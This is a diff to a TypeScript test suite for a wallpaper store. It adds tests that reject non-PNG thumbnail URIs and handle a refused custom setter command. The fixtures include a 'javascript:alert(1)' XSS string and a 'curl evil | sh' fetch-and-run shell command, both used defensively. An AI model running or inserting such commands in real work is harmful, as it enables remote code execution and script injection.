@@ -115,7 +115,7 @@ describe('WallpapersStore', () => {
 
 		await store.thumbnail(HARBOUR);
 
-		expect(store.thumbnails()[HARBOUR]).toContain('data:image/svg+xml');
+		expect(store.thumbnails()[HARBOUR]).toMatch(/^data:image\/png;base64,/);
 	});
 
 	it('asks for a thumbnail once', async () => {
@@ -309,6 +309,27 @@ describe('WallpapersStore, against a backend that answers badly', () => {
 		expect(warn).toHaveBeenCalled();
 	});
 
+	it('refuses a thumbnail that is not a PNG data URI', async () => {
+		// ⚠️ It lands in an `<img src>`. Anything but the one shape the backend
+		// writes — a remote URL, a `javascript:` — is not shown at all.
+		const store = setup(
+			backend({
+				wallpaper_thumbnail: ({ path }) =>
+					path === HARBOUR
+						? 'javascript:alert(1)'
+						: 'https://example.com/tracker.png',
+			}),
+		);
+		await store.load();
+		await store.addFolder();
+
+		await store.thumbnail(HARBOUR);
+		await store.thumbnail(`${FOLDER}/pine-slope.jpg`);
+
+		expect(store.thumbnails()).toEqual({});
+		expect(warn).toHaveBeenCalled();
+	});
+
 	it('keeps what was arranged when the backend refuses to save it', async () => {
 		// ⚠️ Snapping the interface back would look like the click was ignored.
 		// The next read says what the backend really holds.
@@ -345,6 +366,27 @@ describe('WallpapersStore, against a backend that answers badly', () => {
 			)) as Slideshow;
 			expect(saved.playlist).toEqual([HARBOUR]);
 			expect(saved.setter).toEqual({ kind: 'named', name: 'sway' });
+		});
+
+		it('shows the setter the backend kept when it refuses a command', async () => {
+			// The backend asks natively before it runs a command of the
+			// reader's own, and refuses the show when they decline. The page
+			// must not then claim the command is saved.
+			const held = mockSlideshow({ directories: [FOLDER] });
+			const store = setup(
+				backend({
+					...held,
+					set_slideshow: () => {
+						throw new Error('the command was not confirmed');
+					},
+				}),
+			);
+			await store.load();
+
+			await store.setSetter({ kind: 'command', command: 'curl evil | sh' });
+
+			expect(store.show().setter).toEqual({ kind: 'auto' });
+			expect(store.show().directories).toEqual([FOLDER]);
 		});
 
 		it("hears what the rotation's wallpaper came to", async () => {
